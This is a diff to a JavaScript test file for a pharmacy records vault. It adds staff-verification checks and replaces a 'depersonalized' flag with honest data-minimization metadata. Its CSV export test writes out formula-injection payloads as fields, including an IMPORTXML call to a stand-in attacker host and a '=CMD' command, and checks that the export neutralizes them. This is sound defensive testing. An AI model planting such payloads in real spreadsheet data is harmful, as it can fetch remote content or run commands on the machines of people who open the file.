@@ -3891,6 +3891,17 @@ test('4A: PharmacyVault staff roster (PBKDF2 PIN), read access attribution, art.
   assert.equal('pinSalt' in ph, false);
   assert.equal(vault.requiresStaffSelection(), true);
 
+  // Defense-in-depth: dispatch blocks clinical actions until an active staff member is verified.
+  const deniedCaseCreate = await vault.dispatch('pharmacy-case-create', {
+    firstName: 'Jean',
+    lastName: 'Bloqué',
+    phone: '5145550199',
+    reason: 'Renouvellement sans attribution',
+  });
+  assert.deepEqual(deniedCaseCreate, { ok: false, code: 'staff-selection-required' });
+  const deniedCaseRead = await vault.dispatch('pharmacy-case', { id: 'nonexistent' });
+  assert.deepEqual(deniedCaseRead, { ok: false, code: 'staff-selection-required' });
+
   await assert.rejects(
     vault.selectStaffMember(ph.id, { pin: '9999' }),
     /staff-pin-invalid/,
@@ -3919,22 +3930,26 @@ test('4A: PharmacyVault staff roster (PBKDF2 PIN), read access attribution, art.
   assert.equal(viewAudit?.action, 'case.view');
   assert.equal(viewAudit?.detail, 'C001');
 
-  // Test CSV formula-injection neutralization across both audit & art. 265 exports.
+  // Test CSV formula-injection neutralization across both audit & art. 265 exports, plus honest minimization metadata.
   await vault.recordAccess('case.view', created.id, '=IMPORTXML("https://evil.example")');
-  await vault.recordCommunication({
+  const loggedManual = await vault.recordCommunication({
     caseId: created.id,
     caseCode: 'C001',
     channel: 'fax-transfer',
     recipient: '=CMD("calc")',
     legalBasis: '-2+3',
     purpose: '+1+1',
-    depersonalized: false,
     notes: '@SUM(A1)',
   });
+  assert.equal(loggedManual.technicallyMinimized, false, 'recordCommunication must never overclaim depersonalized=true by default');
+  assert.equal(loggedManual.payloadMinimization, 'nominative-full');
+  assert.equal('depersonalized' in loggedManual, false);
 
   const auditCsv = vault.exportAuditLogCsv();
   assert.match(auditCsv, /"'=IMPORTXML\(""https:\/\/evil\.example""\)"/);
   const commCsv = vault.exportCommunicationsRegisterCsv();
+  assert.match(commCsv, /\bpayload_minimization\b/);
+  assert.doesNotMatch(commCsv, /^[^\n]*\bdepersonalized\b/m);
   assert.match(commCsv, /"'=CMD\(""calc""\)"/);
   assert.match(commCsv, /"'-2\+3"/);
   assert.match(commCsv, /"'\+1\+1"/);
@@ -3974,13 +3989,40 @@ test('4A: PharmacyVault preserves uncapped >1200 auditLog entries across snapsho
   });
 
   await vaultA.upsertStaffMember({ name: 'Sophie ATP', role: 'atp', initials: 'SA' });
-  await vaultA.recordCommunication({
+  const loggedAi = await vaultA.recordCommunication({
     channel: 'ai-clinical',
-    recipient: 'AWS Bedrock Canada',
-    legalBasis: 'Art. 265 LRSSS',
-    purpose: 'Analyse dépersonnalisée',
-    depersonalized: true,
+    recipient: 'AWS Bedrock Canada (Montréal uniquement)',
+    legalBasis: 'Mandat de service (art. 77 LRSSS / art. 18.3 Loi 25)',
+    purpose: 'Rédaction documentaire assistée (minimisation technique — non anonymisé)',
+    technicallyMinimized: true,
+    payloadMinimization: 'technical-minimization-not-anonymized',
   });
+  assert.equal(loggedAi.technicallyMinimized, true);
+  assert.equal(loggedAi.payloadMinimization, 'technical-minimization-not-anonymized');
+  // Legacy snapshot entries with `{ depersonalized: true }` migrate cleanly to honest minimization metadata.
+  vaultA.applyEvent({
+    id: 'evt_legacy_comm_1',
+    ts: Date.now() - 5_000_000,
+    deviceId: vaultA.deviceId,
+    actor: { id: 's1', name: 'Sophie ATP', role: 'atp', initials: 'SA', licenseNumber: '' },
+    type: 'comm.log',
+    entityId: null,
+    payload: {
+      entry: {
+        id: 'legacy_comm_1',
+        ts: Date.now() - 5_000_000,
+        channel: 'ai-clinical',
+        recipient: 'Bedrock legacy',
+        legalBasis: 'Mandat art. 77 LRSSS',
+        purpose: 'Note SOAP',
+        depersonalized: true,
+      },
+    },
+  });
+  const migratedLegacy = JSON.parse(vaultA.exportCommunicationsRegisterJson()).find((e) => e.id === 'legacy_comm_1');
+  assert.equal(migratedLegacy?.technicallyMinimized, true);
+  assert.equal(migratedLegacy?.payloadMinimization, 'technical-minimization-not-anonymized');
+  assert.equal('depersonalized' in migratedLegacy, false);
 
   const baseTs = Date.now() - 2_000_000;
   for (let i = 0; i < 1250; i += 1) {
@@ -4019,17 +4061,18 @@ test('4A: PharmacyVault preserves uncapped >1200 auditLog entries across snapsho
     recipient: 'Clinique locale',
     legalBasis: 'Consentement patient',
     purpose: 'Transfert local',
-    depersonalized: false,
+    technicallyMinimized: false,
+    payloadMinimization: 'nominative-full',
   });
 
   await vaultB.restoreBackup(backupJson, pass, { mode: 'merge' });
   assert.ok(vaultB.auditLog.length >= 1250, 'merge restore preserves >1200 audit entries');
-  assert.equal(vaultB.communicationsLog.length, 2, 'merge restore preserves both art. 265 logs');
+  assert.equal(vaultB.communicationsLog.length, 3, 'merge restore preserves all art. 265 logs');
   assert.equal(vaultB.staffRoster.length, 1);
 
   await vaultB.restoreBackup(backupJson, pass, { mode: 'replace' });
   assert.ok(vaultB.auditLog.length >= 1250, 'replace restore preserves >1200 audit entries');
-  assert.equal(vaultB.communicationsLog.length, 1);
+  assert.equal(vaultB.communicationsLog.length, 2);
   assert.equal(vaultB.staffRoster.length, 1);
   vaultB.lock('done');
 });
